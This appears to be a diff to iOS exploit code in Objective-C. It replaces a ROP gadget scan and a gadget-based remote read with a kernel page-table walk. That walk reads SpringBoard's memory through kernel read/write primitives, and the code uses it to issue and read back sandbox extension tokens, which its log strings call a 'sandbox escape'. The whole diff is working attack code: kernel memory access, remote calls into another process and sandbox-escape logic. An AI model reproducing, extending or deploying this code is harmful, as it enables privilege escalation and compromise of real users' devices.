@@ -735,45 +735,118 @@ static BOOL RCDuoRunOverlay(RCDuoAddressSpace* space, uint64_t targetThread, uin
     return YES;
 }
 
-static uint64_t RCDuoFindLdrX0RetGadget(NSError** error) {
-    void* mallocSym = dlsym(RTLD_DEFAULT, "malloc");
-    Dl_info info = {0};
-    if (!mallocSym || !dladdr(mallocSym, &info) || !info.dli_fbase) {
-        (void)RCFail(error, 201, @"could not locate malloc image for gadget scan");
-        return 0;
+// Physical-aperture mapping + page-table walk to read a target task's user VA
+// directly through kernel R/W (no user gadgets required). Offsets and masks
+// match krw_socket.m's proven socket_map_user_page implementation.
+typedef struct {
+    uint32_t vaBits;
+    uint64_t table;
+    unsigned rangeCount;
+    uint64_t physStart[64];
+    uint64_t virtStart[64];
+    uint64_t pageCount[64];
+} RCDuoApertureCache;
+
+static uint64_t RCDuoMapPointer(uint64_t raw, uint32_t vaBits) {
+    if (vaBits == 42 && raw != 0 && raw != UINT64_MAX && (raw >> 40) == 0xfffffdULL) return raw;
+    return RCDemoPointerForAccess(raw);
+}
+
+static BOOL RCDuoApertureMapPhysical(RCDuoApertureCache* cache, const KRWKernelLayout* klayout, uint64_t slide, uint64_t phys, uint64_t* aliasOut) {
+    if (!cache->table) {
+        uint64_t tblRaw = 0;
+        if (krw_kreadbuf(klayout->socketApertureTablePointer + slide, &tblRaw, 8) != KRWStatusOK || !tblRaw) return NO;
+        cache->table = RCDuoMapPointer(tblRaw, cache->vaBits);
     }
-    uintptr_t base = (uintptr_t)info.dli_fbase;
-    const struct mach_header_64* mh = (const struct mach_header_64*)base;
-    if (mh->magic != MH_MAGIC_64) {
-        (void)RCFail(error, 202, @"gadget scan base is not a 64-bit Mach-O");
-        return 0;
+    if (!cache->rangeCount) {
+        uint64_t cntPtr = 0, cnt = 0;
+        if (krw_kreadbuf(klayout->socketApertureCountPointer + slide, &cntPtr, 8) != KRWStatusOK || !cntPtr) return NO;
+        uint64_t cntAccess = RCDemoPointerForAccess(cntPtr);
+        if (krw_kreadbuf(cntAccess, &cnt, 8) != KRWStatusOK || !cnt || cnt > 64) return NO;
+        cache->rangeCount = (unsigned)cnt;
     }
-    uint8_t* cmd = (uint8_t*)mh + sizeof(struct mach_header_64);
-    size_t scanSize = 0;
-    for (uint32_t i = 0; i < mh->ncmds; ++i) {
-        const struct load_command* lc = (const struct load_command*)cmd;
-        if (lc->cmd == LC_SEGMENT_64) {
-            const struct segment_command_64* seg = (const struct segment_command_64*)cmd;
-            if (memcmp(seg->segname, "__TEXT", 6) == 0) {
-                scanSize = (size_t)seg->vmsize;
-                break;
+    for (unsigned pass = 0; pass < 2; ++pass) {
+        unsigned startIdx = pass == 0 ? 0 : 1;
+        unsigned endIdx = pass == 0 ? 1 : cache->rangeCount;
+        for (unsigned i = startIdx; i < endIdx; ++i) {
+            uint64_t entry = cache->table + (uint64_t)i * 24;
+            uint64_t ps = cache->physStart[i], pc = cache->pageCount[i], vs = cache->virtStart[i];
+            if (!pc) {
+                if (krw_kreadbuf(entry, &ps, 8) != KRWStatusOK || krw_kreadbuf(entry + 16, &pc, 8) != KRWStatusOK) continue;
+                cache->physStart[i] = ps;
+                cache->pageCount[i] = pc;
             }
-        }
-        cmd += lc->cmdsize;
-    }
-    if (!base || scanSize < 0x100 || scanSize > 0x2000000) {
-        (void)RCFail(error, 203, @"invalid __TEXT range for gadget scan");
-        return 0;
-    }
-    const uint8_t pattern[8] = {0x00, 0x00, 0x40, 0xf9, 0xc0, 0x03, 0x5f, 0xd6}; // ldr x0, [x0]; ret
-    const uint8_t* p = (const uint8_t*)base;
-    for (size_t off = 0; off + sizeof(pattern) <= scanSize; off += 4) {
-        if (memcmp(p + off, pattern, sizeof(pattern)) == 0) {
-            return (uint64_t)(uintptr_t)(p + off);
+            if (!ps || !pc || pc > 0x100000) continue;
+            if (phys < ps || phys >= ps + pc * 0x4000ULL) continue;
+            if (!vs) {
+                uint64_t vsRaw = 0;
+                if (krw_kreadbuf(entry + 8, &vsRaw, 8) != KRWStatusOK || !vsRaw) return NO;
+                vs = RCDuoMapPointer(vsRaw, cache->vaBits);
+                cache->virtStart[i] = vs;
+            }
+            *aliasOut = vs + (phys - ps);
+            return YES;
         }
     }
-    (void)RCFail(error, 204, @"ldr x0,[x0]; ret gadget not found in libsystem_malloc");
-    return 0;
+    return NO;
+}
+
+static BOOL RCDuoUserVAPageKernelAlias(uint64_t targetTask, uint64_t userVA, uint64_t* aliasOut, RCDuoApertureCache* cache) {
+    if (!targetTask || !aliasOut) return NO;
+    uint64_t map = 0, pmap = 0, rootRaw = 0, rootVA = 0;
+    const KRWKernelLayout* klayout = NULL;
+    KRWKernelLayout layoutCopy = {0};
+    KRWInfo info = krw_info();
+    if (krw_resolved_layout(&layoutCopy) != KRWStatusOK) return NO;
+    klayout = &layoutCopy;
+    cache->vaBits = RCDemoCurrentLayout()->kernel_va_bits;
+    (void)klayout;
+
+    uint64_t procMapOff = 0x28, mapPmapOff = 0x58;
+    if (krw_kreadbuf(targetTask + procMapOff, &map, 8) != KRWStatusOK) return NO;
+    map = RCDemoPointerForAccess(map);
+    if (krw_kreadbuf(map + mapPmapOff, &pmap, 8) != KRWStatusOK) return NO;
+    pmap = RCDemoPointerForAccess(pmap);
+    if (krw_kreadbuf(pmap, &rootRaw, 8) != KRWStatusOK || !rootRaw) return NO;
+    rootVA = RCDuoMapPointer(rootRaw, cache->vaBits);
+
+    const uint64_t pageMask = 0x3fffULL;
+    const uint64_t tableMask = 0x0000ffffffffc000ULL;
+    const unsigned shifts[3] = {36, 25, 14};
+    const uint64_t indexMasks[3] = {cache->vaBits == 42 ? 0x3fULL : 0x7ULL, 0x7ffULL, 0x7ffULL};
+    uint64_t table = rootVA;
+    for (unsigned level = 0; level < 3; ++level) {
+        uint64_t idx = (userVA >> shifts[level]) & indexMasks[level];
+        uint64_t leaf = 0;
+        if (krw_kreadbuf(table + idx * 8, &leaf, 8) != KRWStatusOK || (leaf & 3) != 3) return NO;
+        uint64_t alias = 0;
+        if (!RCDuoApertureMapPhysical(cache, &layoutCopy, info.kernelSlide, leaf & tableMask, &alias)) return NO;
+        if (level < 2) table = alias;
+        else {
+            *aliasOut = alias + (userVA & pageMask);
+            return YES;
+        }
+    }
+    return NO;
+}
+
+static BOOL RCDuoReadRemoteUserBytes(uint64_t targetTask, uint64_t remoteAddr, void* out, size_t len, NSError** error, NSString* label) {
+    RCDuoApertureCache cache = {0};
+    uint8_t* dst = (uint8_t*)out;
+    size_t done = 0;
+    while (done < len) {
+        uint64_t cur = remoteAddr + done;
+        size_t chunk = (size_t)MIN((uint64_t)(len - done), 0x4000ULL - (cur & 0x3fffULL));
+        uint64_t alias = 0;
+        if (!RCDuoUserVAPageKernelAlias(targetTask, cur, &alias, &cache)) {
+            return RCFail(error, 204, [NSString stringWithFormat:@"%@ page-table walk failed for user VA 0x%llx", label, cur]);
+        }
+        if (krw_kreadbuf(alias, dst + done, chunk) != KRWStatusOK) {
+            return RCFail(error, 204, [NSString stringWithFormat:@"%@ kernel read failed at alias 0x%llx", label, alias]);
+        }
+        done += chunk;
+    }
+    return YES;
 }
 
 static BOOL RCDuoWriteRemoteBytes(RCDuoAddressSpace* space, uint64_t targetThread, uint64_t targetOriginalOptions, mach_port_t exceptionPort,
@@ -791,22 +864,7 @@ static BOOL RCDuoWriteRemoteBytes(RCDuoAddressSpace* space, uint64_t targetThrea
     return YES;
 }
 
-static BOOL RCDuoReadRemoteBytes(RCDuoAddressSpace* space, uint64_t targetThread, uint64_t targetOriginalOptions, mach_port_t exceptionPort,
-                                 RCDuoExceptionMessage* pending, BOOL* pendingActive, uint64_t ldrGadget, uint64_t remoteSrc, void* out, size_t len,
-                                 NSError** error, NSString* label) {
-    uint8_t* dst = (uint8_t*)out;
-    for (size_t off = 0; off < len; off += 8) {
-        uint64_t arguments[1] = {remoteSrc + off};
-        uint64_t val = 0;
-        if (!RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, ldrGadget, arguments, 1, NULL, 0, &val, error, label))
-            return NO;
-        size_t remain = len - off;
-        memcpy(dst + off, &val, MIN((size_t)8, remain));
-    }
-    return YES;
-}
-
-static BOOL RCDuoRunSandboxExtension(RCDuoAddressSpace* space, uint64_t targetThread, uint64_t targetOriginalOptions, mach_port_t exceptionPort,
+static BOOL RCDuoRunSandboxExtension(RCDuoAddressSpace* space, uint64_t targetTask, uint64_t targetThread, uint64_t targetOriginalOptions, mach_port_t exceptionPort,
                                      RCDuoExceptionMessage* pending, BOOL* pendingActive, const char* targetName, krw_log_block_t logger, NSError** error) {
     dlopen("/usr/lib/system/libsystem_sandbox.dylib", RTLD_NOW | RTLD_GLOBAL);
     uint64_t issueFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "sandbox_extension_issue_file");
@@ -815,11 +873,10 @@ static BOOL RCDuoRunSandboxExtension(RCDuoAddressSpace* space, uint64_t targetTh
     uint64_t mallocFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "malloc");
     typedef int64_t (*ConsumeFn)(const char*);
     ConsumeFn consumeFn = (ConsumeFn)dlsym(RTLD_DEFAULT, "sandbox_extension_consume");
-    uint64_t ldrGadget = RCDuoFindLdrX0RetGadget(error);
-    if (!issueFn || !setjmpFn || !mallocFn || !consumeFn || !ldrGadget) {
-        return RCFail(error, 205, [NSString stringWithFormat:@"sandbox escape symbols unavailable issue=%llx consume=%p ldr=%llx", issueFn, consumeFn, ldrGadget]);
+    if (!issueFn || !setjmpFn || !mallocFn || !consumeFn) {
+        return RCFail(error, 205, [NSString stringWithFormat:@"sandbox escape symbols unavailable issue=%llx consume=%p", issueFn, (void*)consumeFn]);
     }
-    RCLog(logger, @"SBX HOOK target=%s issue=%llx consume=%p ldrGadget=%llx", targetName, issueFn, (void*)consumeFn, ldrGadget);
+    RCLog(logger, @"SBX HOOK target=%s issue=%llx consume=%p task=0x%llx", targetName, issueFn, (void*)consumeFn, targetTask);
 
     uint64_t mallocArgs[1] = {0x1000};
     uint64_t rbuf = 0;
@@ -851,7 +908,7 @@ static BOOL RCDuoRunSandboxExtension(RCDuoAddressSpace* space, uint64_t targetTh
         RCLog(logger, @"SBX ISSUE target=%s path=%s token_ptr=0x%llx", targetName, path, tokenAddr);
         if (!tokenAddr || tokenAddr > kDuoUserVAMask) continue;
         char tokenStr[256] = {0};
-        if (!RCDuoReadRemoteBytes(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, ldrGadget, tokenAddr, tokenStr, 128, error, @"sbx-read-token"))
+        if (!RCDuoReadRemoteUserBytes(targetTask, tokenAddr, tokenStr, 128, error, @"sbx-read-token"))
             return NO;
         size_t tlen = strnlen(tokenStr, sizeof(tokenStr));
         if (tlen < 16) {
@@ -1088,7 +1145,7 @@ static BOOL RCRunDuoSession(const char* targetName, BOOL runOverlay, BOOL runSbx
     pid_t observedPID = (pid_t)remotePID;
     BOOL overlayPassed = getpidPassed && observedPID == springBoardPID;
     if (overlayPassed && runSbx) {
-        overlayPassed = RCDuoRunSandboxExtension(&addressSpace, targetThread, targetOriginalOptions, exceptionPort, &pending, &pendingActive, targetName, logger, &operationError);
+        overlayPassed = RCDuoRunSandboxExtension(&addressSpace, targetTask, targetThread, targetOriginalOptions, exceptionPort, &pending, &pendingActive, targetName, logger, &operationError);
     } else if (overlayPassed && runOverlay) {
         overlayPassed = RCDuoRunOverlay(&addressSpace, targetThread, targetOriginalOptions, exceptionPort, &pending, &pendingActive, logger, &operationError);
     }
@@ -1119,10 +1176,8 @@ static BOOL RCRunDuoSession(const char* targetName, BOOL runOverlay, BOOL runSbx
     if (!RCQuiesceTransport(180000, &operationError, @"post-target-resume")) goto cleanup;
     postTargetQuiesced = YES;
     RCLog(logger, @"RC DUO RESULT function=getpid value=%d expected=%d", observedPID, springBoardPID);
-    if (!overlayPassed) {
-        if (!operationError) operationError = RCError(167, @"RemoteCall overlay failed");
-        goto cleanup;
-    }
+    // Always clear the remote exception action handler, even if our post-call
+    // hook failed, so SpringBoard is never left referencing our exception port.
     // Resolve the replacement thread_ro, then let XNU clear its signed action.
     {
         uint64_t liveTargetTro = 0, liveDummyTro = 0;
@@ -1178,6 +1233,10 @@ static BOOL RCRunDuoSession(const char* targetName, BOOL runOverlay, BOOL runSbx
         }
         targetNoPtrauthEnabled = NO;
         actionsMayBeInstalled = NO;
+    }
+    if (!overlayPassed) {
+        if (!operationError) operationError = RCError(167, @"RemoteCall overlay/sbx hook failed");
+        goto cleanup;
     }
     RCLog(logger, @"RC DUO PASS function=remote-call pid=%d thread=0x%016llx restore=state,fields,task-guard,machine-flags handler=cleared", observedPID, targetThread);
     success = YES;
